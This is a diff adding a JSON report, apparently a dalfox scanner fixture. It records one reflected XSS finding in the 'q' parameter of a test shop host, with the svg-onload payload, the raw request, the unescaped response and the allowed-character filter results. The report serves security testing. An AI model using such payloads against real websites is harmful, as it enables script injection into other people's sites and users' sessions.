@@ -1,0 +1,72 @@
+{
+  "findings": [
+    {
+      "confidence": "high",
+      "confidence_reason": "payload reached an executable position in the parsed response",
+      "cwe": "CWE-79",
+      "data": "http://shop.example.test:8080/raw?q=%3Csvg%20onload%3Dalert%281%29%20class%3Ddlx4d9f924b%3E",
+      "detection_method": "reflection",
+      "evidence": "DOM verification successful for param q (DOM marker)",
+      "filter": {
+        "allowed": [
+          "\"",
+          "$",
+          "'",
+          "(",
+          ")",
+          "+",
+          ",",
+          "-",
+          ".",
+          "/",
+          ":",
+          ";",
+          "<",
+          "=",
+          ">",
+          "[",
+          "\\",
+          "]",
+          "`",
+          "{",
+          "|",
+          "}"
+        ],
+        "blocked": []
+      },
+      "inject_type": "inHTML",
+      "location": "Query",
+      "message_id": 606,
+      "message_str": "Triggered XSS Payload (DOM marker): q=<svg onload=alert(1) class=dlx4d9f924b>",
+      "method": "GET",
+      "param": "q",
+      "payload": "<svg onload=alert(1) class=dlx4d9f924b>",
+      "request": "GET /raw?q=%3Csvg%20onload%3Dalert%281%29%20class%3Ddlx4d9f924b%3E HTTP/1.1\r\nHost: shop.example.test:8080\r\n",
+      "response": "<html><body><h1>Results</h1><p>You searched for: <svg onload=alert(1) class=dlx4d9f924b></p></body></html>",
+      "severity": "High",
+      "type": "V",
+      "type_description": "Vulnerable - dalfox asserts this input is exploitable; act on it"
+    }
+  ],
+  "meta": {
+    "dalfox_version": "3.3.0",
+    "dedup_mode": "exact",
+    "failed_requests": 0,
+    "findings_count": 1,
+    "incomplete": false,
+    "scan_duration_ms": 143,
+    "target_summary": [
+      {
+        "findings_count": 1,
+        "method": "GET",
+        "status": "findings",
+        "target": "http://shop.example.test:8080/raw?q=hello"
+      }
+    ],
+    "targets": [
+      "http://shop.example.test:8080/raw?q=hello"
+    ],
+    "targets_deduplicated": 0,
+    "total_requests": 8
+  }
+}
